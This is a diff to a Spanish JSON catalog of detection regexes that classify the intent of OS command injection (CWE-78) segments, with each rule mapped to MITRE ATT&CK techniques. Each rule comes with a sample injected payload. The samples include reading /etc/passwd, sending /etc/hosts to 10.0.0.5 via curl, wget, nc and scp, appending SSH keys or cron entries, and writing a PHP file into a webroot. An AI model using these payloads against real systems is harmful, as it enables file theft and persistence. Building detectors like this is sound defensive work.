@@ -1,14 +1,352 @@
 {
   "nombre": "cwe78",
-  "_nota": "Catálogo provisional del sprint 1. Las listas de palabras clave por intención las redacta el equipo a partir de fuentes citables (documentación de commix, MITRE ATT&CK) y se formalizan en docs/dataset/protocolo.md (sprint 2). Cada entrada es una expresión regular, insensible a mayúsculas, que se busca en cada segmento inyectado.",
-  "metacaracteres": [";", "&&", "||", "|", "&", "$(", "`", "\n", ">", "<", "${IFS}", "$IFS"],
+  "_nota": "Catálogo v0 del Sprint 1 (criterio C3 de docs/sprint-1/cierre.md): provisional y no evaluativo. Cada expresión es una heurística propia del equipo, insensible a mayúsculas, que se busca en cada segmento inyectado; la técnica de MITRE ATT&CK que se cita es su fundamento conceptual, no una validación de la expresión. No sustituye el conjunto de datos del Sprint 2 ni el clasificador del Sprint 5. Ver README.md.",
+  "metacaracteres": [
+    ";",
+    "&&",
+    "||",
+    "|",
+    "&",
+    "$(",
+    "`",
+    "\n",
+    ">",
+    "<",
+    "${IFS}",
+    "$IFS"
+  ],
   "separadores": "\\s*(?:;|&&|\\|\\||\\||&|\\n|`|\\$\\(|\\))\\s*",
-  "prioridad": ["persistencia", "exfiltracion", "movimiento_lateral", "descarga_herramientas", "reconocimiento"],
+  "prioridad": [
+    "persistencia",
+    "exfiltracion",
+    "movimiento_lateral",
+    "descarga_herramientas",
+    "reconocimiento"
+  ],
   "palabras_clave": {
-    "reconocimiento": [],
-    "descarga_herramientas": [],
-    "persistencia": [],
-    "exfiltracion": [],
-    "movimiento_lateral": []
+    "reconocimiento": [
+      "^(?:sudo\\s+)?(?:\\S*/)?whoami\\b(?!.*\\s(?:--help|--version|(?-i:-V))\\b)",
+      "^(?:sudo\\s+)?(?:\\S*/)?id\\b(?!.*\\s(?:--help|--version|(?-i:-V))\\b)",
+      "^(?:sudo\\s+)?(?:\\S*/)?uname\\b(?!.*\\s(?:--help|--version|(?-i:-V))\\b)",
+      "^(?:sudo\\s+)?(?:\\S*/)?hostname\\b(?!.*\\s(?:--help|--version|(?-i:-V))\\b)",
+      "^(?:sudo\\s+)?(?:\\S*/)?(?:cat|head|tail|less|more|grep|awk|cut)\\b(?!.*\\s(?:--help|--version|(?-i:-V))\\b).*/etc/(?:os-release|issue|lsb-release)\\b",
+      "^(?:sudo\\s+)?(?:\\S*/)?(?:(?:cat|head|tail|less|more|grep|awk|cut)\\b(?!.*\\s(?:--help|--version|(?-i:-V))\\b).*/etc/(?:passwd|group)\\b|getent\\b(?!.*\\s(?:--help|--version|(?-i:-V))\\b)\\s+(?:passwd|group)\\b)",
+      "^(?:sudo\\s+)?(?:\\S*/)?(?:ifconfig\\b|ip\\s+(?:a|addr|address|r|route)\\b)(?!.*\\s(?:--help|--version|(?-i:-V))\\b)",
+      "^(?:sudo\\s+)?(?:\\S*/)?(?:netstat\\b(?!.*\\s(?:--help|--version|(?-i:-V))\\b)|ss\\b(?!.*\\s(?:--help|--version|(?-i:-V))\\b)\\s+-[a-z]+)",
+      "^(?:sudo\\s+)?(?:\\S*/)?ps\\s+(?:aux|-ef|-e)\\b(?!.*\\s(?:--help|--version|(?-i:-V))\\b)",
+      "^(?:sudo\\s+)?(?:\\S*/)?(?:ls\\b|pwd\\b|find\\s+/)(?!.*\\s(?:--help|--version|(?-i:-V))\\b)"
+    ],
+    "descarga_herramientas": [
+      "^(?:sudo\\s+)?(?:\\S*/)?wget\\b(?!.*\\s(?:--help|--version|(?-i:-V))\\b)",
+      "^(?:sudo\\s+)?(?:\\S*/)?curl\\b(?!.*\\s(?:--help|--version|(?-i:-V))\\b)",
+      "^(?:sudo\\s+)?(?:\\S*/)?tftp\\b(?!.*\\s(?:--help|--version|(?-i:-V))\\b)",
+      "^(?:sudo\\s+)?(?:\\S*/)?(?:scp|sftp|rsync)\\b(?!.*\\s(?:--help|--version|(?-i:-V))\\b)"
+    ],
+    "persistencia": [
+      "^(?:sudo\\s+)?(?:\\S*/)?crontab\\b(?!.*\\s(?:-l|--help|--version|(?-i:-V))\\b)",
+      ">{1,2}\\s*/etc/cron",
+      "^(?:sudo\\s+)?(?:\\S*/)?(?:useradd|adduser)\\b(?!.*\\s(?:--help|--version|(?-i:-V))\\b)",
+      ">{1,2}\\s*\\S*authorized_keys",
+      ">{1,2}\\s*\\S*\\.(?:bashrc|bash_profile|profile|zshrc)\\b",
+      "^(?:sudo\\s+)?(?:\\S*/)?systemctl\\s+enable\\b(?!.*\\s(?:--help|--version|(?-i:-V))\\b)|>{1,2}\\s*/etc/systemd/system/",
+      ">{1,2}\\s*\\S*\\.(?:php\\d?|phtml)\\b"
+    ],
+    "exfiltracion": [
+      "^(?:sudo\\s+)?(?:\\S*/)?curl\\b(?!.*\\s(?:--help|--version|(?-i:-V))\\b).*\\s(?:-T|--upload-file|-F|--form|-d|--data(?:-binary|-raw|-urlencode)?)\\b",
+      "^(?:sudo\\s+)?(?:\\S*/)?wget\\b(?!.*\\s(?:--help|--version|(?-i:-V))\\b).*--post-(?:file|data)\\b",
+      "^(?:sudo\\s+)?(?:\\S*/)?(?:nc|ncat|netcat)\\b(?!.*\\s(?:--help|--version|(?-i:-V))\\b).*<\\s*\\S+",
+      "^(?:sudo\\s+)?(?:\\S*/)?scp\\b(?!.*\\s(?:--help|--version|(?-i:-V))\\b)\\s+(?:-\\S+\\s+)*[^\\s@:]+\\s+\\S+@[^\\s:]+:"
+    ],
+    "movimiento_lateral": [
+      "^(?:sudo\\s+)?(?:\\S*/)?ssh\\b(?!.*\\s(?:--help|--version|(?-i:-V))\\b).*\\s[\\w.-]+@[\\w.-]+",
+      "^(?:sudo\\s+)?(?:\\S*/)?sshpass\\b(?!.*\\s(?:--help|--version|(?-i:-V))\\b)"
+    ]
+  },
+  "_reglas": [
+    {
+      "id": "R01",
+      "intencion": "reconocimiento",
+      "expresion": "^(?:sudo\\s+)?(?:\\S*/)?whoami\\b(?!.*\\s(?:--help|--version|(?-i:-V))\\b)",
+      "tecnica": "T1033",
+      "ejemplo": "127.0.0.1;whoami"
+    },
+    {
+      "id": "R02",
+      "intencion": "reconocimiento",
+      "expresion": "^(?:sudo\\s+)?(?:\\S*/)?id\\b(?!.*\\s(?:--help|--version|(?-i:-V))\\b)",
+      "tecnica": "T1033",
+      "ejemplo": "127.0.0.1;id"
+    },
+    {
+      "id": "R03",
+      "intencion": "reconocimiento",
+      "expresion": "^(?:sudo\\s+)?(?:\\S*/)?uname\\b(?!.*\\s(?:--help|--version|(?-i:-V))\\b)",
+      "tecnica": "T1082",
+      "ejemplo": "127.0.0.1|uname -a"
+    },
+    {
+      "id": "R04",
+      "intencion": "reconocimiento",
+      "expresion": "^(?:sudo\\s+)?(?:\\S*/)?hostname\\b(?!.*\\s(?:--help|--version|(?-i:-V))\\b)",
+      "tecnica": "T1082",
+      "ejemplo": "127.0.0.1;hostname"
+    },
+    {
+      "id": "R05",
+      "intencion": "reconocimiento",
+      "expresion": "^(?:sudo\\s+)?(?:\\S*/)?(?:cat|head|tail|less|more|grep|awk|cut)\\b(?!.*\\s(?:--help|--version|(?-i:-V))\\b).*/etc/(?:os-release|issue|lsb-release)\\b",
+      "tecnica": "T1082",
+      "ejemplo": "127.0.0.1;cat /etc/os-release"
+    },
+    {
+      "id": "R06",
+      "intencion": "reconocimiento",
+      "expresion": "^(?:sudo\\s+)?(?:\\S*/)?(?:(?:cat|head|tail|less|more|grep|awk|cut)\\b(?!.*\\s(?:--help|--version|(?-i:-V))\\b).*/etc/(?:passwd|group)\\b|getent\\b(?!.*\\s(?:--help|--version|(?-i:-V))\\b)\\s+(?:passwd|group)\\b)",
+      "tecnica": "T1087.001",
+      "ejemplo": "127.0.0.1;cat /etc/passwd"
+    },
+    {
+      "id": "R07",
+      "intencion": "reconocimiento",
+      "expresion": "^(?:sudo\\s+)?(?:\\S*/)?(?:ifconfig\\b|ip\\s+(?:a|addr|address|r|route)\\b)(?!.*\\s(?:--help|--version|(?-i:-V))\\b)",
+      "tecnica": "T1016",
+      "ejemplo": "127.0.0.1;ip addr"
+    },
+    {
+      "id": "R08",
+      "intencion": "reconocimiento",
+      "expresion": "^(?:sudo\\s+)?(?:\\S*/)?(?:netstat\\b(?!.*\\s(?:--help|--version|(?-i:-V))\\b)|ss\\b(?!.*\\s(?:--help|--version|(?-i:-V))\\b)\\s+-[a-z]+)",
+      "tecnica": "T1049",
+      "ejemplo": "127.0.0.1;netstat -an"
+    },
+    {
+      "id": "R09",
+      "intencion": "reconocimiento",
+      "expresion": "^(?:sudo\\s+)?(?:\\S*/)?ps\\s+(?:aux|-ef|-e)\\b(?!.*\\s(?:--help|--version|(?-i:-V))\\b)",
+      "tecnica": "T1057",
+      "ejemplo": "127.0.0.1;ps aux"
+    },
+    {
+      "id": "R10",
+      "intencion": "reconocimiento",
+      "expresion": "^(?:sudo\\s+)?(?:\\S*/)?(?:ls\\b|pwd\\b|find\\s+/)(?!.*\\s(?:--help|--version|(?-i:-V))\\b)",
+      "tecnica": "T1083",
+      "ejemplo": "127.0.0.1;ls -la"
+    },
+    {
+      "id": "R11",
+      "intencion": "descarga_herramientas",
+      "expresion": "^(?:sudo\\s+)?(?:\\S*/)?wget\\b(?!.*\\s(?:--help|--version|(?-i:-V))\\b)",
+      "tecnica": "T1105",
+      "ejemplo": "127.0.0.1;wget http://10.0.0.5/x.sh"
+    },
+    {
+      "id": "R12",
+      "intencion": "descarga_herramientas",
+      "expresion": "^(?:sudo\\s+)?(?:\\S*/)?curl\\b(?!.*\\s(?:--help|--version|(?-i:-V))\\b)",
+      "tecnica": "T1105",
+      "ejemplo": "127.0.0.1;curl -o /tmp/x http://10.0.0.5/x"
+    },
+    {
+      "id": "R13",
+      "intencion": "descarga_herramientas",
+      "expresion": "^(?:sudo\\s+)?(?:\\S*/)?tftp\\b(?!.*\\s(?:--help|--version|(?-i:-V))\\b)",
+      "tecnica": "T1105",
+      "ejemplo": "127.0.0.1;tftp 10.0.0.5"
+    },
+    {
+      "id": "R14",
+      "intencion": "descarga_herramientas",
+      "expresion": "^(?:sudo\\s+)?(?:\\S*/)?(?:scp|sftp|rsync)\\b(?!.*\\s(?:--help|--version|(?-i:-V))\\b)",
+      "tecnica": "T1105",
+      "ejemplo": "127.0.0.1;scp u@10.0.0.5:/x /tmp/x"
+    },
+    {
+      "id": "R15",
+      "intencion": "persistencia",
+      "expresion": "^(?:sudo\\s+)?(?:\\S*/)?crontab\\b(?!.*\\s(?:-l|--help|--version|(?-i:-V))\\b)",
+      "tecnica": "T1053.003",
+      "ejemplo": "127.0.0.1;crontab /tmp/c"
+    },
+    {
+      "id": "R16",
+      "intencion": "persistencia",
+      "expresion": ">{1,2}\\s*/etc/cron",
+      "tecnica": "T1053.003",
+      "ejemplo": "127.0.0.1;echo x >> /etc/crontab"
+    },
+    {
+      "id": "R17",
+      "intencion": "persistencia",
+      "expresion": "^(?:sudo\\s+)?(?:\\S*/)?(?:useradd|adduser)\\b(?!.*\\s(?:--help|--version|(?-i:-V))\\b)",
+      "tecnica": "T1136.001",
+      "ejemplo": "127.0.0.1;useradd eve"
+    },
+    {
+      "id": "R18",
+      "intencion": "persistencia",
+      "expresion": ">{1,2}\\s*\\S*authorized_keys",
+      "tecnica": "T1098.004",
+      "ejemplo": "127.0.0.1;echo k >> ~/.ssh/authorized_keys"
+    },
+    {
+      "id": "R19",
+      "intencion": "persistencia",
+      "expresion": ">{1,2}\\s*\\S*\\.(?:bashrc|bash_profile|profile|zshrc)\\b",
+      "tecnica": "T1546.004",
+      "ejemplo": "127.0.0.1;echo x >> ~/.bashrc"
+    },
+    {
+      "id": "R20",
+      "intencion": "persistencia",
+      "expresion": "^(?:sudo\\s+)?(?:\\S*/)?systemctl\\s+enable\\b(?!.*\\s(?:--help|--version|(?-i:-V))\\b)|>{1,2}\\s*/etc/systemd/system/",
+      "tecnica": "T1543.002",
+      "ejemplo": "127.0.0.1;systemctl enable x"
+    },
+    {
+      "id": "R21",
+      "intencion": "persistencia",
+      "expresion": ">{1,2}\\s*\\S*\\.(?:php\\d?|phtml)\\b",
+      "tecnica": "T1505.003",
+      "ejemplo": "127.0.0.1;echo x > /var/www/html/public/s.php"
+    },
+    {
+      "id": "R22",
+      "intencion": "exfiltracion",
+      "expresion": "^(?:sudo\\s+)?(?:\\S*/)?curl\\b(?!.*\\s(?:--help|--version|(?-i:-V))\\b).*\\s(?:-T|--upload-file|-F|--form|-d|--data(?:-binary|-raw|-urlencode)?)\\b",
+      "tecnica": "T1048",
+      "ejemplo": "127.0.0.1;curl -T /etc/hosts http://10.0.0.5/"
+    },
+    {
+      "id": "R23",
+      "intencion": "exfiltracion",
+      "expresion": "^(?:sudo\\s+)?(?:\\S*/)?wget\\b(?!.*\\s(?:--help|--version|(?-i:-V))\\b).*--post-(?:file|data)\\b",
+      "tecnica": "T1048",
+      "ejemplo": "127.0.0.1;wget --post-file=/etc/hosts http://10.0.0.5/"
+    },
+    {
+      "id": "R24",
+      "intencion": "exfiltracion",
+      "expresion": "^(?:sudo\\s+)?(?:\\S*/)?(?:nc|ncat|netcat)\\b(?!.*\\s(?:--help|--version|(?-i:-V))\\b).*<\\s*\\S+",
+      "tecnica": "T1048",
+      "ejemplo": "127.0.0.1;nc 10.0.0.5 9 < /etc/hosts"
+    },
+    {
+      "id": "R25",
+      "intencion": "exfiltracion",
+      "expresion": "^(?:sudo\\s+)?(?:\\S*/)?scp\\b(?!.*\\s(?:--help|--version|(?-i:-V))\\b)\\s+(?:-\\S+\\s+)*[^\\s@:]+\\s+\\S+@[^\\s:]+:",
+      "tecnica": "T1048",
+      "ejemplo": "127.0.0.1;scp /etc/hosts u@10.0.0.5:/tmp"
+    },
+    {
+      "id": "R26",
+      "intencion": "movimiento_lateral",
+      "expresion": "^(?:sudo\\s+)?(?:\\S*/)?ssh\\b(?!.*\\s(?:--help|--version|(?-i:-V))\\b).*\\s[\\w.-]+@[\\w.-]+",
+      "tecnica": "T1021.004",
+      "ejemplo": "127.0.0.1;ssh -i k root@10.0.0.7"
+    },
+    {
+      "id": "R27",
+      "intencion": "movimiento_lateral",
+      "expresion": "^(?:sudo\\s+)?(?:\\S*/)?sshpass\\b(?!.*\\s(?:--help|--version|(?-i:-V))\\b)",
+      "tecnica": "T1021.004",
+      "ejemplo": "127.0.0.1;sshpass -p x ssh u@10.0.0.7"
+    }
+  ],
+  "_fuentes": {
+    "attack": {
+      "nombre": "MITRE ATT&CK Enterprise",
+      "version": "v20.1",
+      "publicada": "2026-11-05",
+      "datos": "https://github.com/mitre/cti/tree/ATT%26CK-v20.1/enterprise-attack"
+    },
+    "commix": {
+      "nombre": "commix, wiki Usage",
+      "revision": "ef5b376b98303963f34c8fe927963dd57c97fcfb",
+      "url": "https://github.com/commixproject/commix/wiki/Usage/ef5b376b98303963f34c8fe927963dd57c97fcfb",
+      "uso": "solo apoyo: categorías de acciones que automatiza una herramienta de inyección; no se copian sus órdenes"
+    },
+    "tecnicas": {
+      "T1033": {
+        "nombre": "System Owner/User Discovery",
+        "tactica": "TA0007 Discovery",
+        "url": "https://attack.mitre.org/versions/v20/techniques/T1033/"
+      },
+      "T1082": {
+        "nombre": "System Information Discovery",
+        "tactica": "TA0007 Discovery",
+        "url": "https://attack.mitre.org/versions/v20/techniques/T1082/"
+      },
+      "T1087.001": {
+        "nombre": "Account Discovery: Local Account",
+        "tactica": "TA0007 Discovery",
+        "url": "https://attack.mitre.org/versions/v20/techniques/T1087/001/"
+      },
+      "T1016": {
+        "nombre": "System Network Configuration Discovery",
+        "tactica": "TA0007 Discovery",
+        "url": "https://attack.mitre.org/versions/v20/techniques/T1016/"
+      },
+      "T1049": {
+        "nombre": "System Network Connections Discovery",
+        "tactica": "TA0007 Discovery",
+        "url": "https://attack.mitre.org/versions/v20/techniques/T1049/"
+      },
+      "T1057": {
+        "nombre": "Process Discovery",
+        "tactica": "TA0007 Discovery",
+        "url": "https://attack.mitre.org/versions/v20/techniques/T1057/"
+      },
+      "T1083": {
+        "nombre": "File and Directory Discovery",
+        "tactica": "TA0007 Discovery",
+        "url": "https://attack.mitre.org/versions/v20/techniques/T1083/"
+      },
+      "T1105": {
+        "nombre": "Ingress Tool Transfer",
+        "tactica": "TA0011 Command and Control",
+        "url": "https://attack.mitre.org/versions/v20/techniques/T1105/"
+      },
+      "T1053.003": {
+        "nombre": "Scheduled Task/Job: Cron",
+        "tactica": "TA0003 Persistence",
+        "url": "https://attack.mitre.org/versions/v20/techniques/T1053/003/"
+      },
+      "T1136.001": {
+        "nombre": "Create Account: Local Account",
+        "tactica": "TA0003 Persistence",
+        "url": "https://attack.mitre.org/versions/v20/techniques/T1136/001/"
+      },
+      "T1098.004": {
+        "nombre": "Account Manipulation: SSH Authorized Keys",
+        "tactica": "TA0003 Persistence",
+        "url": "https://attack.mitre.org/versions/v20/techniques/T1098/004/"
+      },
+      "T1546.004": {
+        "nombre": "Event Triggered Execution: Unix Shell Configuration Modification",
+        "tactica": "TA0003 Persistence",
+        "url": "https://attack.mitre.org/versions/v20/techniques/T1546/004/"
+      },
+      "T1543.002": {
+        "nombre": "Create or Modify System Process: Systemd Service",
+        "tactica": "TA0003 Persistence",
+        "url": "https://attack.mitre.org/versions/v20/techniques/T1543/002/"
+      },
+      "T1505.003": {
+        "nombre": "Server Software Component: Web Shell",
+        "tactica": "TA0003 Persistence",
+        "url": "https://attack.mitre.org/versions/v20/techniques/T1505/003/"
+      },
+      "T1048": {
+        "nombre": "Exfiltration Over Alternative Protocol",
+        "tactica": "TA0010 Exfiltration",
+        "url": "https://attack.mitre.org/versions/v20/techniques/T1048/"
+      },
+      "T1021.004": {
+        "nombre": "Remote Services: SSH",
+        "tactica": "TA0008 Lateral Movement",
+        "url": "https://attack.mitre.org/versions/v20/techniques/T1021/004/"
+      }
+    }
   }
 }
